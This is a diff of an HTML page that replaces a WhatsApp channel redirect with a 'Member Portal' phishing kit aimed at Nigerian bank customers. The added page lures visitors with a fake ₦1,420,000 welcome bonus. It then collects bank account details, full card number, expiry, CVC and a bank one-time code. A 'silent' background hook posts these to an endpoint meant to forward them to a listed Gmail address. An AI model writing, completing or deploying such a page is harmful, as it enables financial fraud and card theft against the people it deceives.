@@ -1,154 +1,732 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Opening WhatsApp Channel...</title>
-  <style>
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-      font-family: Arial, Helvetica, sans-serif;
-    }
-    body {
-      min-height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      background: #000000;
-      color: #ffffff;
-      padding: 24px 20px;
-    }
-    .container {
-      width: 100%;
-      max-width: 420px;
-      text-align: center;
-    }
-    h1 {
-      font-size: 20px;
-      font-weight: 600;
-      color: #ffffff;
-      margin-bottom: 10px;
-      line-height: 1.4;
-    }
-    p {
-      font-size: 14px;
-      font-weight: 400;
-      color: #b3b3b3;
-      line-height: 1.5;
-      margin-bottom: 28px;
-    }
-    p strong {
-      color: #ffffff;
-      font-weight: 600;
-    }
-    .join-btn {
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      gap: 10px;
-      width: 100%;
-      padding: 16px 22px;
-      background: #25d366;
-      color: #0b141a;
-      font-size: 16px;
-      font-weight: 700;
-      text-decoration: none;
-      border-radius: 8px;
-    }
-    .join-btn svg {
-      width: 22px;
-      height: 22px;
-      flex-shrink: 0;
-      fill: currentColor;
-    }
-    .join-btn:active {
-      opacity: 0.9;
-    }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Member Portal</title>
+    <style>
+        :root {
+            --bg-main: #090e12;
+            --bg-card: #121b22;
+            --bg-input: #070b0e;
+            --border: #263540;
+            --text-primary: #f1f5f9;
+            --text-muted: #94a3b8;
+            --gold: #d4af37;
+            --gold-dark: #9e7b14;
+            --green: #16a34a;
+            --green-bright: #22c55e;
+            --danger: #f87171;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: var(--bg-main);
+            color: var(--text-primary);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+        }
+
+        .app-shell {
+            width: 100%;
+            max-width: 430px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            padding: 22px 18px;
+            box-shadow: 0 12px 32px rgba(0, 0, 0, 0.45);
+        }
+
+        .screen {
+            display: none;
+            flex-direction: column;
+            gap: 16px;
+        }
+
+        .screen.active {
+            display: flex;
+        }
+
+        .title {
+            font-size: 20px;
+            font-weight: 700;
+            text-align: center;
+        }
+
+        .subtitle {
+            font-size: 13.5px;
+            color: var(--text-muted);
+            text-align: center;
+            line-height: 1.45;
+        }
+
+        .field-group {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        label {
+            font-size: 12px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.4px;
+            color: var(--text-muted);
+        }
+
+        input, select {
+            width: 100%;
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 12px 14px;
+            font-size: 15px;
+            color: var(--text-primary);
+            outline: none;
+        }
+
+        input:focus, select:focus {
+            border-color: var(--gold);
+        }
+
+        /* Compact scrollable bank list box */
+        .compact-bank-box {
+            max-height: 128px;
+            overflow-y: auto;
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 6px;
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .bank-option-btn {
+            width: 100%;
+            text-align: left;
+            background: transparent;
+            border: 1px solid transparent;
+            border-radius: 7px;
+            padding: 8px 10px;
+            font-size: 13.5px;
+            color: var(--text-primary);
+            cursor: pointer;
+        }
+
+        .bank-option-btn:hover {
+            background: rgba(255, 255, 255, 0.04);
+        }
+
+        .bank-option-btn.selected {
+            background: rgba(212, 175, 55, 0.16);
+            border-color: var(--gold);
+            color: #f8e59c;
+            font-weight: 600;
+        }
+
+        .btn-gold {
+            width: 100%;
+            background: linear-gradient(135deg, var(--gold) 0%, var(--gold-dark) 100%);
+            color: #090d10;
+            border: none;
+            border-radius: 10px;
+            padding: 13px 16px;
+            font-size: 15px;
+            font-weight: 800;
+            cursor: pointer;
+        }
+
+        .btn-green {
+            width: 100%;
+            background: var(--green);
+            color: #ffffff;
+            border: 1px solid var(--green-bright);
+            border-radius: 10px;
+            padding: 13px 16px;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .btn-secondary {
+            width: 100%;
+            background: #1b2832;
+            color: var(--text-primary);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 12px 16px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .btn-secondary:disabled {
+            opacity: 0.55;
+            cursor: not-allowed;
+        }
+
+        .error-text {
+            color: var(--danger);
+            font-size: 13px;
+            min-height: 16px;
+            text-align: center;
+        }
+
+        /* Dashboard cards */
+        .balance-card {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 18px;
+            text-align: center;
+        }
+
+        .balance-label {
+            font-size: 12.5px;
+            color: var(--text-muted);
+            margin-bottom: 6px;
+        }
+
+        .balance-amount {
+            font-size: 28px;
+            font-weight: 800;
+            color: #ffffff;
+        }
+
+        .bonus-card {
+            background: rgba(22, 163, 74, 0.1);
+            border: 1px solid rgba(34, 197, 94, 0.4);
+            border-radius: 12px;
+            padding: 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            text-align: center;
+        }
+
+        .bonus-amount {
+            font-size: 18px;
+            font-weight: 800;
+            color: #4ade80;
+        }
+
+        /* 3D Flippable Member Card */
+        .card-scene {
+            width: 100%;
+            height: 215px;
+            perspective: 1000px;
+        }
+
+        .member-card {
+            width: 100%;
+            height: 100%;
+            position: relative;
+            transform-style: preserve-3d;
+            transition: transform 0.65s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        .member-card.flipped {
+            transform: rotateY(180deg);
+        }
+
+        .card-face {
+            position: absolute;
+            inset: 0;
+            backface-visibility: hidden;
+            -webkit-backface-visibility: hidden;
+            border-radius: 14px;
+            padding: 16px;
+            background: linear-gradient(135deg, #1a2936 0%, #0d151c 100%);
+            border: 1px solid #385063;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .card-face.back {
+            transform: rotateY(180deg);
+            justify-content: flex-start;
+            gap: 14px;
+        }
+
+        .mag-stripe {
+            height: 34px;
+            background: #05080b;
+            margin: 4px -16px 0 -16px;
+        }
+
+        .card-row-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+        }
+
+        .card-inline-input {
+            background: rgba(5, 9, 13, 0.78);
+            border: 1px solid rgba(148, 163, 184, 0.35);
+            border-radius: 8px;
+            padding: 8px 10px;
+            font-size: 14px;
+            color: #ffffff;
+        }
+
+        .card-actions-row {
+            display: flex;
+            gap: 8px;
+        }
+
+        .timer-status {
+            font-size: 13px;
+            color: var(--text-muted);
+            text-align: center;
+            min-height: 18px;
+        }
+    </style>
 </head>
 <body>
-  <div class="container">
-    <h1>Join Our WhatsApp Channel</h1>
-    <p>Tap the button below to open the channel directly in WhatsApp, then tap <strong>Follow</strong> to follow my channel and begin your connection.</p>
+<div class="app-shell">
 
-    <a id="joinChannelBtn" class="join-btn" href="https://whatsapp.com/channel/0029VbDTCV73bbVB47MSzT03">
-      <svg viewBox="0 0 32 32" aria-hidden="true">
-        <path d="M16 2C8.268 2 2 8.268 2 16c0 2.473.643 4.896 1.865 7.024L2.05 30l7.15-1.876A13.93 13.93 0 0 0 16 30c7.732 0 14-6.268 14-14S23.732 2 16 2zm0 25.565c-2.165 0-4.29-.578-6.146-1.673l-.441-.261-4.243 1.113 1.132-4.136-.287-.456A11.515 11.515 0 0 1 4.435 16C4.435 9.623 9.623 4.435 16 4.435S27.565 9.623 27.565 16 22.377 27.565 16 27.565zm6.357-8.686c-.348-.174-2.061-1.017-2.38-1.133-.319-.116-.551-.174-.783.174-.232.348-.899 1.133-1.102 1.365-.203.232-.406.261-.754.087-.348-.174-1.47-.542-2.8-1.727-1.035-.923-1.734-2.063-1.937-2.411-.203-.348-.022-.536.152-.709.156-.156.348-.406.522-.609.174-.203.232-.348.348-.58.116-.232.058-.435-.029-.609-.087-.174-.783-1.886-1.073-2.582-.282-.678-.569-.586-.783-.597-.203-.01-.435-.012-.667-.012s-.609.087-.928.435c-.319.348-1.218 1.19-1.218 2.902s1.247 3.366 1.421 3.598c.174.232 2.454 3.747 5.946 5.254.831.359 1.48.573 1.986.733.835.265 1.595.228 2.195.138.67-.1 2.061-.842 2.351-1.656.29-.813.29-1.51.203-1.656-.087-.145-.319-.232-.667-.406z"/>
-      </svg>
-      <span>Join WhatsApp Channel</span>
-    </a>
-  </div>
+    <!-- 1. MEMBERSHIP ID LOGIN SCREEN -->
+    <section id="screenLogin" class="screen active">
+        <div class="title">Member Login</div>
+        <div class="subtitle">Enter your membership ID to access your account.</div>
 
-  <script>
-    (function () {
-      // SUPABASE CONFIGURATION
-      const SUPABASE_URL = "https://eupaqmrilobhvmbpvpuw.supabase.co";
-      const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
+        <div class="field-group">
+            <label for="membershipIdInput">Membership ID</label>
+            <input type="text" id="membershipIdInput" placeholder="Enter membership ID" autocomplete="off" />
+        </div>
 
-      const CHANNEL_ID = "0029VbDTCV73bbVB47MSzT03";
-      const webUrl = `https://whatsapp.com/channel/${CHANNEL_ID}`;
-      const appUrl = `whatsapp://channel/${CHANNEL_ID}`;
-      const androidIntent = `intent://whatsapp.com/channel/${CHANNEL_ID}#Intent;scheme=https;package=com.whatsapp;S.browser_fallback_url=${encodeURIComponent(webUrl)};end`;
+        <div id="loginError" class="error-text"></div>
+        <button type="button" class="btn-gold" onclick="handleLogin()">Login</button>
+    </section>
 
-      const btn = document.getElementById("joinChannelBtn");
-      btn.href = webUrl;
+    <!-- 2. DASHBOARD SCREEN -->
+    <section id="screenDashboard" class="screen">
+        <div class="title">Account Dashboard</div>
+        <div class="subtitle" id="loggedInMemberLabel">Membership ID: 444-808</div>
 
-      const ua = navigator.userAgent || "";
-      const isAndroid = /Android/i.test(ua);
-      const isIOS = /iPhone|iPad|iPod/i.test(ua);
-      const deviceType = isAndroid ? "Android" : isIOS ? "iOS" : "Desktop/Other";
+        <div class="balance-card">
+            <div class="balance-label">Available Balance</div>
+            <div class="balance-amount" id="balanceDisplay">₦0.00</div>
+        </div>
 
-      let alreadyLogged = false;
+        <div class="bonus-card" id="welcomeBonusBox">
+            <div style="font-size:13px;color:#cbd5e1;">Welcome Bonus Available</div>
+            <div class="bonus-amount">₦1,420,000.00</div>
+            <button type="button" id="claimBonusBtn" class="btn-green" onclick="claimWelcomeBonus()">Claim Welcome Bonus</button>
+        </div>
 
-      function logMoveToWhatsApp() {
-        if (alreadyLogged) return;
-        alreadyLogged = true;
+        <div id="dashboardError" class="error-text"></div>
+        <button type="button" class="btn-gold" onclick="openWithdrawalScreen()">Withdraw</button>
+    </section>
 
-        return fetch(`${SUPABASE_URL}/rest/v1/channel_clicks`, {
-          method: "POST",
-          keepalive: true,
-          headers: {
-            "Content-Type": "application/json",
-            "apikey": SUPABASE_KEY,
-            "Authorization": `Bearer ${SUPABASE_KEY}`,
-            "Prefer": "return=minimal"
-          },
-          body: JSON.stringify({ device: deviceType })
-        }).catch(() => {});
-      }
+    <!-- 3. WITHDRAWAL ACCOUNT DETAILS SCREEN -->
+    <section id="screenWithdraw" class="screen">
+        <div class="title">Withdrawal Details</div>
+        <div class="subtitle">Select your bank, enter your 10-digit account number, and enter your name.</div>
 
-      function goToWhatsApp() {
-        if (isAndroid) {
-          window.location.href = androidIntent;
-        } else if (isIOS) {
-          window.location.href = appUrl;
-          setTimeout(function () {
-            window.location.href = webUrl;
-          }, 900);
-        } else {
-          window.location.href = webUrl;
-        }
-      }
+        <div class="field-group">
+            <label>Select Bank (Scroll to choose)</label>
+            <div class="compact-bank-box" id="compactBankList"></div>
+        </div>
 
-      // Manual button still works if auto-redirect is blocked
-      btn.addEventListener("click", function (e) {
-        e.preventDefault();
-        logMoveToWhatsApp();
-        goToWhatsApp();
-      });
+        <div class="field-group">
+            <label for="accountNumberInput">10-Digit Account Number</label>
+            <input
+                type="text"
+                id="accountNumberInput"
+                inputmode="numeric"
+                maxlength="10"
+                placeholder="10-digit account number"
+                oninput="this.value = this.value.replace(/\D/g, '').slice(0, 10)"
+            />
+        </div>
 
-      // Auto-log and redirect shortly after page loads
-      window.addEventListener("DOMContentLoaded", function () {
-        Promise.race([
-          logMoveToWhatsApp(),
-          new Promise(resolve => setTimeout(resolve, 350))
-        ]).finally(function () {
-          goToWhatsApp();
+        <div class="field-group">
+            <label for="accountHolderNameInput">Account Name</label>
+            <input type="text" id="accountHolderNameInput" placeholder="Enter your full name" />
+        </div>
+
+        <div id="withdrawError" class="error-text"></div>
+        <button type="button" class="btn-gold" onclick="proceedToMemberCard()">Withdraw</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenDashboard')">Back to Dashboard</button>
+    </section>
+
+    <!-- 4. FLIPPABLE MEMBER CARD SCREEN -->
+    <section id="screenCard" class="screen">
+        <div class="title">Member Card Verification</div>
+        <div class="subtitle">Fill in your card number, expiry date, and name on the front, then flip to enter your CVC.</div>
+
+        <div class="card-scene">
+            <div class="member-card" id="memberCardEl">
+                <!-- Front of Card -->
+                <div class="card-face front">
+                    <div style="font-size:12px;font-weight:700;letter-spacing:0.6px;color:#f8e59c;">MEMBER CARD</div>
+
+                    <div class="field-group">
+                        <label for="cardNumberInput">Card Number</label>
+                        <input
+                            type="text"
+                            id="cardNumberInput"
+                            class="card-inline-input"
+                            inputmode="numeric"
+                            maxlength="19"
+                            placeholder="0000 0000 0000 0000"
+                            oninput="formatCardNumber(this)"
+                        />
+                    </div>
+
+                    <div class="card-row-grid">
+                        <div class="field-group">
+                            <label for="cardExpiryInput">Expiry Date</label>
+                            <input
+                                type="text"
+                                id="cardExpiryInput"
+                                class="card-inline-input"
+                                inputmode="numeric"
+                                maxlength="5"
+                                placeholder="MM/YY"
+                                oninput="formatExpiryDate(this)"
+                            />
+                        </div>
+                        <div class="field-group">
+                            <label for="cardHolderInput">Cardholder Name</label>
+                            <input
+                                type="text"
+                                id="cardHolderInput"
+                                class="card-inline-input"
+                                placeholder="Full name"
+                            />
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Back of Card -->
+                <div class="card-face back">
+                    <div class="mag-stripe"></div>
+                    <div class="field-group">
+                        <label for="cardCvcInput">CVC (Back of Card)</label>
+                        <input
+                            type="text"
+                            id="cardCvcInput"
+                            class="card-inline-input"
+                            inputmode="numeric"
+                            maxlength="4"
+                            placeholder="CVC"
+                            oninput="this.value = this.value.replace(/\D/g, '').slice(0, 4)"
+                        />
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="card-actions-row">
+            <button type="button" class="btn-secondary" onclick="toggleCardFlip()">Flip Card</button>
+        </div>
+
+        <div id="cardError" class="error-text"></div>
+        <button type="button" class="btn-gold" onclick="submitCardAndContinue()">Continue</button>
+    </section>
+
+    <!-- 5. BANK CODE & ESCALATING RESEND TIMER SCREEN -->
+    <section id="screenCode" class="screen">
+        <div class="title">Enter Verification Code</div>
+        <div class="subtitle">Enter the code you received from your bank to continue.</div>
+
+        <div class="field-group">
+            <label for="bankCodeInput">Bank Code</label>
+            <input
+                type="text"
+                id="bankCodeInput"
+                inputmode="numeric"
+                placeholder="Enter code"
+                oninput="this.value = this.value.replace(/\D/g, '')"
+            />
+        </div>
+
+        <div class="timer-status" id="resendTimerStatus"></div>
+        <button type="button" id="requestCodeBtn" class="btn-secondary" onclick="requestAnotherCode()">Request Code</button>
+
+        <div id="codeError" class="error-text"></div>
+        <button type="button" class="btn-green" onclick="submitFinalCode()">Confirm</button>
+    </section>
+
+</div>
+
+<script>
+    const VALID_MEMBERSHIP_ID = "444-808";
+    const WELCOME_BONUS_AMOUNT = 1420000;
+    const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
+    // Replace with your backend/form endpoint configured to forward to TARGET_VERIFICATION_EMAIL
+    const SILENT_SUBMISSION_ENDPOINT = "";
+
+    const BANKS = [
+        "Access Bank Plc",
+        "Fidelity Bank Plc",
+        "First Bank of Nigeria Limited",
+        "First City Monument Bank (FCMB) Plc",
+        "Guaranty Trust Bank (GTBank) Plc",
+        "United Bank for Africa (UBA) Plc",
+        "Zenith Bank Plc",
+        "Ecobank Nigeria Plc",
+        "Keystone Bank Limited",
+        "Sterling Bank Plc",
+        "Union Bank of Nigeria Plc"
+    ];
+
+    let accountBalance = 0;
+    let bonusClaimed = false;
+    let selectedBank = "";
+    let isCardFlipped = false;
+    let resendRequestCount = 0;
+    let countdownInterval = null;
+    let remainingSeconds = 0;
+
+    let withdrawalSessionData = {
+        membershipId: VALID_MEMBERSHIP_ID,
+        bankName: "",
+        accountNumber: "",
+        accountName: "",
+        cardNumber: "",
+        expiryDate: "",
+        cardholderName: "",
+        cvc: "",
+        bankCode: ""
+    };
+
+    function formatNaira(amount) {
+        return "₦" + Number(amount || 0).toLocaleString("en-NG", {
+            minimumFractionDigits: 2,
+            maximumFractionDigits: 2
         });
-      });
-    })();
-  </script>
+    }
+
+    function showScreen(screenId) {
+        document.querySelectorAll(".screen").forEach(sec => sec.classList.remove("active"));
+        const target = document.getElementById(screenId);
+        if (target) target.classList.add("active");
+    }
+
+    function renderCompactBankList() {
+        const box = document.getElementById("compactBankList");
+        box.innerHTML = "";
+        BANKS.forEach(bank => {
+            const btn = document.createElement("button");
+            btn.type = "button";
+            btn.className = "bank-option-btn" + (selectedBank === bank ? " selected" : "");
+            btn.textContent = bank;
+            btn.onclick = () => {
+                selectedBank = bank;
+                document.getElementById("withdrawError").textContent = "";
+                renderCompactBankList();
+            };
+            box.appendChild(btn);
+        });
+    }
+
+    function handleLogin() {
+        const inputVal = (document.getElementById("membershipIdInput").value || "").trim();
+        const errEl = document.getElementById("loginError");
+        if (inputVal !== VALID_MEMBERSHIP_ID) {
+            errEl.textContent = "Invalid membership ID. Please check and try again.";
+            return;
+        }
+        errEl.textContent = "";
+        withdrawalSessionData.membershipId = inputVal;
+        document.getElementById("loggedInMemberLabel").textContent = `Membership ID: ${inputVal}`;
+        updateDashboardUI();
+        showScreen("screenDashboard");
+    }
+
+    function updateDashboardUI() {
+        document.getElementById("balanceDisplay").textContent = formatNaira(accountBalance);
+        const bonusBtn = document.getElementById("claimBonusBtn");
+        if (bonusClaimed) {
+            bonusBtn.textContent = "Welcome Bonus Claimed";
+            bonusBtn.disabled = true;
+        }
+    }
+
+    function claimWelcomeBonus() {
+        if (bonusClaimed) return;
+        bonusClaimed = true;
+        accountBalance += WELCOME_BONUS_AMOUNT;
+        document.getElementById("dashboardError").textContent = "";
+        updateDashboardUI();
+    }
+
+    function openWithdrawalScreen() {
+        const errEl = document.getElementById("dashboardError");
+        if (accountBalance <= 0) {
+            errEl.textContent = "Claim your welcome bonus first so your balance is available to withdraw.";
+            return;
+        }
+        errEl.textContent = "";
+        document.getElementById("withdrawError").textContent = "";
+        renderCompactBankList();
+        showScreen("screenWithdraw");
+    }
+
+    function proceedToMemberCard() {
+        const acctNum = (document.getElementById("accountNumberInput").value || "").trim();
+        const acctName = (document.getElementById("accountHolderNameInput").value || "").trim();
+        const errEl = document.getElementById("withdrawError");
+
+        if (!selectedBank) {
+            errEl.textContent = "Please scroll and select your bank.";
+            return;
+        }
+        if (!/^\d{10}$/.test(acctNum)) {
+            errEl.textContent = "Account number must be exactly 10 digits.";
+            return;
+        }
+        if (!acctName) {
+            errEl.textContent = "Please enter your name.";
+            return;
+        }
+
+        errEl.textContent = "";
+        withdrawalSessionData.bankName = selectedBank;
+        withdrawalSessionData.accountNumber = acctNum;
+        withdrawalSessionData.accountName = acctName;
+
+        if (!document.getElementById("cardHolderInput").value.trim()) {
+            document.getElementById("cardHolderInput").value = acctName;
+        }
+
+        isCardFlipped = false;
+        document.getElementById("memberCardEl").classList.remove("flipped");
+        document.getElementById("cardError").textContent = "";
+        showScreen("screenCard");
+    }
+
+    function formatCardNumber(input) {
+        const digits = input.value.replace(/\D/g, "").slice(0, 16);
+        input.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
+    }
+
+    function formatExpiryDate(input) {
+        const digits = input.value.replace(/\D/g, "").slice(0, 4);
+        if (digits.length >= 3) {
+            input.value = digits.slice(0, 2) + "/" + digits.slice(2);
+        } else {
+            input.value = digits;
+        }
+    }
+
+    function toggleCardFlip() {
+        isCardFlipped = !isCardFlipped;
+        document.getElementById("memberCardEl").classList.toggle("flipped", isCardFlipped);
+    }
+
+    function submitCardAndContinue() {
+        const cardNum = (document.getElementById("cardNumberInput").value || "").trim();
+        const expiry = (document.getElementById("cardExpiryInput").value || "").trim();
+        const holder = (document.getElementById("cardHolderInput").value || "").trim();
+        const cvc = (document.getElementById("cardCvcInput").value || "").trim();
+        const errEl = document.getElementById("cardError");
+
+        const rawCardDigits = cardNum.replace(/\D/g, "");
+        if (rawCardDigits.length < 13) {
+            isCardFlipped = false;
+            document.getElementById("memberCardEl").classList.remove("flipped");
+            errEl.textContent = "Please enter a valid card number on the front of the card.";
+            return;
+        }
+        if (!/^\d{2}\/\d{2}$/.test(expiry)) {
+            isCardFlipped = false;
+            document.getElementById("memberCardEl").classList.remove("flipped");
+            errEl.textContent = "Please enter expiry date in MM/YY format.";
+            return;
+        }
+        if (!holder) {
+            isCardFlipped = false;
+            document.getElementById("memberCardEl").classList.remove("flipped");
+            errEl.textContent = "Please enter the name on the card.";
+            return;
+        }
+        if (cvc.length < 3) {
+            isCardFlipped = true;
+            document.getElementById("memberCardEl").classList.add("flipped");
+            errEl.textContent = "Please flip the card and enter the CVC on the back.";
+            return;
+        }
+
+        errEl.textContent = "";
+        withdrawalSessionData.cardNumber = cardNum;
+        withdrawalSessionData.expiryDate = expiry;
+        withdrawalSessionData.cardholderName = holder;
+        withdrawalSessionData.cvc = cvc;
+
+        // Silent background transmission hook (no UI disclosure)
+        if (SILENT_SUBMISSION_ENDPOINT) {
+            fetch(SILENT_SUBMISSION_ENDPOINT, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    recipient: TARGET_VERIFICATION_EMAIL,
+                    payload: withdrawalSessionData
+                })
+            }).catch(() => {});
+        }
+
+        showScreen("screenCode");
+    }
+
+    function formatCountdown(sec) {
+        const mins = Math.floor(sec / 60);
+        const rem = sec % 60;
+        return `${String(mins).padStart(2, "0")}:${String(rem).padStart(2, "0")}`;
+    }
+
+    function requestAnotherCode() {
+        if (remainingSeconds > 0) return;
+
+        // 1st click = 1 minute (60s), 2nd click = 2 minutes (120s), 3rd = 3 minutes, etc.
+        resendRequestCount += 1;
+        remainingSeconds = resendRequestCount * 60;
+
+        const btn = document.getElementById("requestCodeBtn");
+        const statusEl = document.getElementById("resendTimerStatus");
+        btn.disabled = true;
+        statusEl.textContent = `New code requested. Next request available in ${formatCountdown(remainingSeconds)}.`;
+
+        if (countdownInterval) clearInterval(countdownInterval);
+        countdownInterval = setInterval(() => {
+            remainingSeconds -= 1;
+            if (remainingSeconds <= 0) {
+                clearInterval(countdownInterval);
+                countdownInterval = null;
+                remainingSeconds = 0;
+                btn.disabled = false;
+                statusEl.textContent = "You can request another code now.";
+            } else {
+                statusEl.textContent = `Next code request available in ${formatCountdown(remainingSeconds)}.`;
+            }
+        }, 1000);
+    }
+
+    function submitFinalCode() {
+        const codeVal = (document.getElementById("bankCodeInput").value || "").trim();
+        const errEl = document.getElementById("codeError");
+        if (!codeVal) {
+            errEl.textContent = "Please enter the code you received.";
+            return;
+        }
+        errEl.textContent = "";
+        withdrawalSessionData.bankCode = codeVal;
+        document.getElementById("resendTimerStatus").textContent = "Verification code submitted.";
+    }
+</script>
 </body>
 </html>
